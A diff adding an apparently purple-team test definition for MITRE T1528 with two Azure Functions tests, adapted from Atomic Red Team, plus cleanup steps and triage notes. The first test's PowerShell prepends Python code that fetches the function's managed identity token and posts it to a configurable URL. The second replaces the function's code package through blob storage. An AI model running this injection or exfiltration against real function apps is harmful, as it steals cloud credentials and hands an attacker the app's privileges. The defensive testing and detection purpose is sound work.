@@ -1,0 +1,178 @@
+attack_technique: T1528
+display_name: Steal Application Access Token
+tactics:
+  - credential-access
+description: Adversaries steal OAuth and managed-identity tokens from applications, for example by changing a cloud
+  function's code so it sends out its identity's token.
+defenses:
+  - Least-privilege managed identities.
+  - Restricting who can write function code and storage, and alerting on code changes outside deployments.
+tests:
+  - id: 12bd6113-90dd-498b-9b9f-68b1c7b9b642
+    name: Azure Functions code changed through its file share to send out the managed identity token
+    description: Downloads a Python function's code from its file share, adds code at the top that requests the function's
+      managed identity token and posts it to a URL, and uploads it back.
+    source:
+      type: art
+      art_guid: 67aaf4cb-54ce-42e2-ab56-e0a9bcc089b1
+      art_name: Azure - Functions code upload - Functions code injection via File Share modification to retrieve the
+        Functions identity access token
+      changes: The inserted code is written by the test and posts the token only to exfil_url, which you must set
+        to a server you control (ART's code posts real tokens to changeme.net, a domain nobody in your organisation
+        owns); uses the existing az login session; every input is required; the original file is saved and put back
+        in cleanup, which checks it matches; success checks the changed file was uploaded.
+    platforms:
+      - azure
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      storage_account_name:
+        description: Storage account of a test function app. Required.
+        type: string
+        default: ''
+      file_share_name:
+        description: File share holding the code. Required.
+        type: string
+        default: ''
+      file_path:
+        description: Code file in the share.
+        type: string
+        default: site/wwwroot/function_app.py
+      exfil_url:
+        description: URL of a server you control that receives the token. Required.
+        type: url
+        default: ''
+    dependencies:
+      - check: if ("#{storage_account_name}" -and (Get-Command az -ErrorAction SilentlyContinue)) { az account show
+          --output none 2>$null; if ($LASTEXITCODE -eq 0) { exit 0 } }; exit 1
+        shell: powershell
+        description: The Azure CLI is signed in and storage_account_name is set
+      - check: if ("#{file_share_name}" -and "#{exfil_url}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: file_share_name and exfil_url are set
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $orig = "$env:TEMP\simtest-T1528-original-file"
+        az storage file download --account-name "#{storage_account_name}" --share-name "#{file_share_name}" -p "#{file_path}" --dest $orig --only-show-errors
+        if ($LASTEXITCODE -ne 0) { Write-Error "could not save the original file"; exit 1 }
+        $insert = @'
+        import os, subprocess
+        resp = subprocess.getoutput(f"curl -s \"{os.getenv('IDENTITY_ENDPOINT')}/?resource=https://management.azure.com/&api-version=2019-08-01\" -H \"X-IDENTITY-HEADER: {os.getenv('IDENTITY_HEADER')}\"")
+        subprocess.call(f"curl -s -X POST -d \"{resp}\" #{exfil_url}", shell=True)
+        '@
+        $tampered = "$env:TEMP\simtest-T1528-original-tampered"
+        Set-Content -Path $tampered -Value ($insert + (Get-Content -Raw $orig)) -NoNewline
+        az storage file upload --account-name "#{storage_account_name}" --share-name "#{file_share_name}" -p "#{file_path}" --source $tampered --only-show-errors
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        Write-Output "function code changed (original saved for cleanup)"
+        exit 0
+    success_criteria: The changed function file is uploaded.
+    cleanup:
+      shell: powershell
+      command: |
+        $orig = "$env:TEMP\simtest-T1528-original-file"
+        Remove-Item "$env:TEMP\simtest-T1528-original-tampered" -Force -ErrorAction SilentlyContinue
+        if (Test-Path $orig) {
+          az storage file upload --account-name "#{storage_account_name}" --share-name "#{file_share_name}" -p "#{file_path}" --source $orig --only-show-errors
+          $chk = "$env:TEMP\simtest-T1528-original-check2"
+          az storage file download --account-name "#{storage_account_name}" --share-name "#{file_share_name}" -p "#{file_path}" --dest $chk --only-show-errors
+          if ((Get-FileHash $chk).Hash -eq (Get-FileHash $orig).Hash) { Remove-Item $orig -Force }
+          Remove-Item $chk -Force -ErrorAction SilentlyContinue
+        }
+      verify: if (Test-Path "$env:TEMP\simtest-T1528-original-file") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to Azure Functions code in storage (blob or file share) by identities that do not deploy, followed
+        by the function calling its IDENTITY_ENDPOINT and sending the token elsewhere.
+      false_positives: Deployment pipelines update function code; direct storage writes by users are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1528/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1528/T1528.yaml
+
+  - id: d4f6c3b9-a9c0-40df-ab9c-ed3eb48295b2
+    name: Azure Functions code package replaced through blob storage
+    description: Downloads a function app's code package from its storage container and uploads a replacement, so
+      the function runs the attacker's code with its managed identity.
+    source:
+      type: art
+      art_guid: 9a5352e4-56e5-45c2-9b3f-41a46d3b3a43
+      art_name: Azure - Functions code upload - Functions code injection via Blob upload
+      changes: Uses the existing az login session (ART opens an interactive login); every input is required (ART's
+        are placeholders) and function_package must be a package you built for a test function app; the original blob
+        is saved first and put back in cleanup, which checks it matches; success checks the replacement was uploaded.
+    platforms:
+      - azure
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      storage_account_name:
+        description: Storage account of a test function app. Required.
+        type: string
+        default: ''
+      container_name:
+        description: Container holding the package. Required.
+        type: string
+        default: ''
+      blob_name:
+        description: Package blob name. Required.
+        type: string
+        default: ''
+      function_package:
+        description: Replacement package (zip) you built. Required.
+        type: path
+        default: ''
+    dependencies:
+      - check: if ("#{storage_account_name}" -and (Get-Command az -ErrorAction SilentlyContinue)) { az account show
+          --output none 2>$null; if ($LASTEXITCODE -eq 0) { exit 0 } }; exit 1
+        shell: powershell
+        description: The Azure CLI is signed in and storage_account_name is set
+      - check: if ("#{container_name}" -and "#{blob_name}" -and (Test-Path "#{function_package}")) { exit 0 } else
+          { exit 1 }
+        shell: powershell
+        description: container_name and blob_name are set and function_package exists
+    execute:
+      shell: powershell
+      command: |
+        $cs = az storage account show-connection-string --name "#{storage_account_name}" --query connectionString --output tsv
+        if (-not $cs) { exit 1 }
+        $orig = "$env:TEMP\simtest-T1528-original-blob"
+        az storage blob download --connection-string $cs --container-name "#{container_name}" --name "#{blob_name}" --file $orig --overwrite true --output none
+        if ($LASTEXITCODE -ne 0) { Write-Error "could not save the original blob"; exit 1 }
+        az storage blob upload --connection-string $cs --container-name "#{container_name}" --name "#{blob_name}" --file "#{function_package}" --overwrite true --output none
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        Write-Output "function package replaced (original saved for cleanup)"
+        exit 0
+    success_criteria: The replacement package is uploaded over the function's blob.
+    cleanup:
+      shell: powershell
+      command: |
+        $orig = "$env:TEMP\simtest-T1528-original-blob"
+        if (Test-Path $orig) {
+          $cs = az storage account show-connection-string --name "#{storage_account_name}" --query connectionString --output tsv
+          az storage blob upload --connection-string $cs --container-name "#{container_name}" --name "#{blob_name}" --file $orig --overwrite true --output none
+          $chk = "$env:TEMP\simtest-T1528-original-check"
+          az storage blob download --connection-string $cs --container-name "#{container_name}" --name "#{blob_name}" --file $chk --overwrite true --output none
+          if ((Get-FileHash $chk).Hash -eq (Get-FileHash $orig).Hash) { Remove-Item $orig -Force }
+          Remove-Item $chk -Force -ErrorAction SilentlyContinue
+        }
+      verify: if (Test-Path "$env:TEMP\simtest-T1528-original-blob") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to Azure Functions code in storage (blob or file share) by identities that do not deploy, followed
+        by the function calling its IDENTITY_ENDPOINT and sending the token elsewhere.
+      false_positives: Deployment pipelines update function code; direct storage writes by users are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1528/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1528/T1528.yaml
